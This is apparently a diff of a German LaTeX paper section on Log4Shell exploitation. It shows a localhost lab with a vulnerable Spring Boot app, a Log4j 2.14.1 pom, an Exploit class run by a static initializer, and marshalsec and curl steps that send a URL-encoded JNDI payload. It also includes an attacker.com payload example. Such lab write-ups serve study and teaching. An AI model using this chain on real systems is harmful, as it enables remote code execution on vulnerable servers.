@@ -2,15 +2,32 @@
 
 Die praktische Ausnutzung von Log4Shell erfolgt in mehreren aufeinander aufbauenden Schritten. Zunächst muss ein Angreifer einen geeigneten Einstiegspunkt identifizieren, über den er kontrollierte Eingaben in die Logging-Infrastruktur einschleusen kann. Anschließend wird eine speziell präparierte Payload konstruiert, die das JNDI-Lookup-Feature missbraucht, um externen Code nachzuladen und auszuführen.
 
+\subsection{Angriffskette im Überblick}
+
+Ein erfolgreicher Log4Shell-Angriff durchläuft typischerweise vier Phasen: (1) Identifikation eines verwundbaren Endpunkts, (2) Einschleusung einer JNDI-Lookup-Payload, (3) Kontaktaufnahme zu einem vom Angreifer kontrollierten LDAP-Server, und (4) Nachladen sowie Ausführung von Schadcode. Die folgenden Abschnitte erläutern diese Phasen im Detail.
+
 \subsection{Exploitvektor}
 
-Die Ausnutzung von Log4Shell erfordert, dass vom Angreifer kontrollierte Eingaben in das Logging-Framework gelangen. Dabei kommen verschiedene Einstiegspunkte in Betracht, die sich in drei Hauptkategorien einteilen lassen:
+Die Ausnutzung von Log4Shell erfordert, dass vom Angreifer kontrollierte Eingaben in das Logging-Framework gelangen. Tabelle \ref{tab:exploit-vectors} zeigt die wichtigsten Angriffsvektoren:
 
-\textbf{HTTP-Header:} Angreifer können manipulierte JNDI-Lookups über Standard-HTTP-Header einschleusen. Besonders anfällig sind Header wie \texttt{User-Agent}, \texttt{X-Forwarded-For}, \texttt{Referer} oder \texttt{X-Api-Version}, da diese häufig zu Analyse- oder Debugging-Zwecken protokolliert werden \cite{crowdstrike-log4shell}.
+\begin{table}[h]
+\centering
+\begin{tabular}{@{}ll@{}}
+\toprule
+\textbf{Kategorie} & \textbf{Beispiele} \\ \midrule
+HTTP-Header & User-Agent, X-Forwarded-For, Referer, X-Api-Version \\
+URL-Parameter & Query-Parameter, POST-Daten, Formularfelder \\
+Indirekte Vektoren & Dateinamen, Cookie-Werte, WebSocket-Nachrichten \\ \bottomrule
+\end{tabular}
+\caption{Häufige Einstiegspunkte für Log4Shell-Angriffe}
+\label{tab:exploit-vectors}
+\end{table}
+
+\textbf{HTTP-Header:} Angreifer können manipulierte JNDI-Lookups über Standard-HTTP-Header einschleusen. Bestimmte HTTP-Header wie \texttt{User-Agent}, \texttt{X-Forwarded-For}, \texttt{Referer} oder \texttt{X-Api-Version} sind besonders exponiert, da sie routinemäßig zur Analyse oder zum Debugging protokolliert werden \cite{crowdstrike-log4shell}.
 
 \textbf{URL-Parameter und POST-Daten:} Query-Parameter sowie Formularfelder stellen direkte Eingabevektoren dar. Jeder Parameter, der vom Application Server oder der Anwendungslogik geloggt wird, kann als Träger der Payload dienen.
 
-\textbf{Indirekte Vektoren:} Auch indirekte Eingabequellen wie Dateinamen bei File-Uploads, Cookie-Werte oder WebSocket-Nachrichten können betroffen sein, sofern diese Werte in Log-Statements verarbeitet werden.
+\textbf{Indirekte Vektoren:} Die Schwachstelle erstreckt sich auch auf indirekte Eingabequellen. Hierzu zählen beispielsweise Dateinamen bei Datei-Uploads, Cookie-Werte oder WebSocket-Nachrichten, vorausgesetzt, diese Daten werden in Log-Statements verarbeitet.
 
 Die Payload folgt dem Schema
 \nolinkurl{${jndi:protokoll://server:port/pfad}$},
@@ -20,9 +37,13 @@ wobei als Protokoll typischerweise \texttt{ldap}, \texttt{ldaps}, \texttt{rmi} o
 \nolinkurl{${jndi:ldap://attacker.com:1389/exploit}$}
 \end{center}
 
-Moderne Frameworks wie Spring Boot verfügen über Mechanismen, die geschweifte Klammern in URL-Parametern automatisch maskieren. Angreifer umgehen diese Schutzmaßnahmen durch URL-Encoding der Payload oder durch Verwendung alternativer Eingabekanäle wie HTTP-Header, die weniger stark gefiltert werden.
+Moderne Frameworks wie Spring Boot verfügen über Mechanismen, die geschweifte Klammern in URL-Parametern automatisch maskieren. Angreifer umgehen diese Filtermechanismen, indem sie die Payload per URL-Encoding verschleiern oder alternative, weniger strikt gefilterte Eingabekanäle, wie zum Beispiel spezifische HTTP-Header, nutzen.
 
 \subsection{Beispielhafter Exploit}
+
+{\small\textit{Die nachfolgend beschriebenen Angriffstechniken wurden in einer isolierten Testumgebung durchgeführt und dienen ausschließlich Bildungs- und Forschungszwecken.}}
+
+\vspace{0.3cm}
 
 Im Folgenden wird die technische Durchführung eines Log4Shell-Angriffs anhand einer kontrollierten Laborumgebung demonstriert. Die Testanwendung basiert auf Spring Boot 2.5.6 und verwendet bewusst die verwundbare Log4j-Version 2.14.1.
 
@@ -30,7 +51,7 @@ Im Folgenden wird die technische Durchführung eines Log4Shell-Angriffs anhand e
 
 Die in Listing \ref{lst:vuln-app-real} dargestellte Spring Boot-Anwendung implementiert einen REST-Endpunkt unter \texttt{/log}, der Benutzereingaben über den Query-Parameter \texttt{input} entgegennimmt. Der übergebene Wert wird direkt an den Logger übergeben, wodurch Log4j die Eingabe verarbeitet und dabei potenzielle JNDI-Lookups auswertet.
 
-\begin{lstlisting}[language=Java, caption={Verwundbare Spring Boot-Anwendung}, label={lst:vuln-app-real}, breaklines=true, breakatwhitespace=true]
+\begin{lstlisting}[language=Java, caption={Verwundbare Spring Boot-Anwendung}, label={lst:vuln-app-real}, breaklines=true, breakatwhitespace=true, float=t]
 package com.lab.log4shell;
 
 import org.springframework.boot.SpringApplication;
@@ -64,7 +85,7 @@ public class App {
 
 Die Maven-Konfiguration in Listing \ref{lst:pom-xml} zeigt die bewusste Einbindung von Log4j 2.14.1. Spring Boot verwendet standardmäßig Logback als Logging-Framework, weshalb zunächst \texttt{spring-boot-starter-logging} ausgeschlossen und durch \texttt{spring-boot-starter-log4j2} ersetzt werden muss. Die explizite Deklaration der Log4j-Abhängigkeiten in Version 2.14.1 überschreibt die von Spring Boot verwalteten Versionen.
 
-\begin{lstlisting}[language=XML, caption={Maven-Konfiguration mit verwundbarer Log4j-Version}, label={lst:pom-xml}, breaklines=true, breakatwhitespace=true]
+\begin{lstlisting}[language=XML, caption={Maven-Konfiguration mit verwundbarer Log4j-Version}, label={lst:pom-xml}, breaklines=true, breakatwhitespace=true, float=t]
 <dependencies>
     <dependency>
         <groupId>org.springframework.boot</groupId>
@@ -99,7 +120,7 @@ Die Maven-Konfiguration in Listing \ref{lst:pom-xml} zeigt die bewusste Einbindu
 
 Für die Ausführung beliebigen Codes wird eine speziell präparierte Java-Klasse benötigt. Listing \ref{lst:exploit-class-real} zeigt eine minimalistische Implementierung, die einen statischen Initializer-Block verwendet. Dieser wird automatisch beim Laden der Klasse durch die JVM ausgeführt, noch bevor eine Objektinstanziierung erfolgt. Im dargestellten Beispiel wird ein neues Terminal-Fenster geöffnet – in realen Angriffsszenarien würden Angreifer typischerweise Reverse Shells, Crypto-Miner oder andere Schadprogramme ausführen.
 
-\begin{lstlisting}[language=Java, caption={Exploit-Klasse mit statischem Initializer}, label={lst:exploit-class-real}, breaklines=true, breakatwhitespace=true]
+\begin{lstlisting}[language=Java, caption={Exploit-Klasse mit statischem Initializer}, label={lst:exploit-class-real}, breaklines=true, breakatwhitespace=true, float=t]
 public class Exploit {
     static {
         try {
@@ -115,9 +136,9 @@ public class Exploit {
 
 \subsubsection{Angriffsdurchführung}
 
-Die vollständige Exploit-Kette erfordert die parallele Ausführung mehrerer Komponenten. Listing \ref{lst:exploit-execution} zeigt die erforderlichen Schritte, die in separaten Terminals ausgeführt werden müssen.
+Die vollständige Exploit-Kette erfordert die parallele Ausführung mehrerer Komponenten. Listing \ref{lst:exploit-execution} zeigt die erforderlichen Schritte, die in separaten Terminal-Sitzungen ausgeführt werden müssen:
 
-\begin{lstlisting}[language=bash, caption={Vollständige Exploit-Durchführung}, label={lst:exploit-execution}, breaklines=true, breakatwhitespace=true, basicstyle=\small\ttfamily]
+\begin{lstlisting}[language=bash, caption={Vollständige Exploit-Durchführung}, label={lst:exploit-execution}, breaklines=true, breakatwhitespace=true, basicstyle=\small\ttfamily, float=t]
 # Terminal 1: Verwundbare Anwendung starten
 cd ~/log4shell-lab/vulnapp
 mvn clean package
@@ -140,24 +161,22 @@ curl "http://localhost:8080/log?input=\
 %24%7Bjndi%3Aldap%3A%2F%2F127.0.0.1%3A1389%2Fa%7D"
 \end{lstlisting}
 
-Die Anwendung muss mit zwei kritischen JVM-Flags gestartet werden:
-\nolinkurl{-Dcom.sun.jndi.ldap.object.trustURLCodebase=true}
-erlaubt das Nachladen von Klassen über HTTP-URLs, während
-\nolinkurl{-Dlog4j2.enableJndiLookup=true}
-die JNDI-Lookup-Funktionalität in Log4j aktiviert.
+Die Anwendung muss mit einer älteren Java 8 Version (z. B. JDK 8u181 oder früher) ausgeführt werden. Neuere Java-Versionen unterbinden standardmäßig das Nachladen von Remote-Klassen über JNDI-Referenzen, weshalb diese ältere Version für den gezeigten Exploit notwendig ist.
 
 Der HTTP-Server stellt die kompilierte Exploit-Klasse unter
 \nolinkurl{http://127.0.0.1:8000/Exploit.class}
-bereit. Parallel dazu fungiert das Tool \texttt{marshalsec} als LDAP-Server, der auf Port 1389 lauscht und eingehende JNDI-Anfragen mit einer Referenz auf den HTTP-Server beantwortet \cite{github-marshalsec}.
+zum Download bereit.
+
+Zur Rolle des LDAP Referral Servers wird das spezialisierte Framework \texttt{marshalsec} eingesetzt. \texttt{marshalsec} ist ein Tool, das für die Sicherheitsforschung und die Durchführung von JNDI-Injection-Angriffen entwickelt wurde. Es umgeht die Komplexität eines vollwertigen LDAP-Servers, indem es sich darauf konzentriert, JNDI-Anfragen entgegenzunehmen und Clients auf externe Codebases umzuleiten.
+
+Im Rahmen des Exploits fungiert \texttt{marshalsec}, das auf Port 1389 lauscht, als LDAP Referral Server. Seine dedizierte Aufgabe ist es, eingehende JNDI-Anfragen mit einem Verweis auf den zuvor eingerichteten HTTP-Server zu beantworten \cite{github-marshalsec}. 
 
 Die eigentliche Angriffspayload
 \nolinkurl{${jndi:ldap://127.0.0.1:1389/a}$}
-muss URL-kodiert übermittelt werden, da Spring Boots Tomcat-Server geschweifte Klammern in Query-Parametern automatisch maskiert. Die kodierte Variante
-\nolinkurl{%24%7Bjndi%3Aldap%3A%2F%2F...}
-umgeht diese Schutzmaßnahme.
+muss URL-kodiert übermittelt werden, da Spring Boots Tomcat-Server geschweifte Klammern in Query-Parametern automatisch maskiert. Die kodierte Variante umgeht diese Schutzmaßnahme.
 
 Beim Eintreffen der HTTP-Anfrage protokolliert Log4j die Eingabe und erkennt das JNDI-Lookup-Muster. Das Framework initiiert eine LDAP-Verbindung zu
 \nolinkurl{127.0.0.1:1389}.
 Der marshalsec-Server antwortet mit einem JNDI-Referenzobjekt, das auf
 \nolinkurl{http://127.0.0.1:8000/Exploit.class}
-verweist. Die JVM folgt dieser Referenz, lädt die Klasse über HTTP nach und führt den statischen Initializer aus, wodurch der Exploit zur Ausführung kommt.
+verweist. Die JVM folgt dieser Referenz, lädt die Klasse über HTTP nach und führt den statischen Initializer aus. Dies führt zur Ausführung des in der \texttt{Exploit}-Klasse definierten Codes auf dem System der verwundbaren Anwendung, typischerweise in Form einer Reverse Shell in realen Angriffsszenarien.
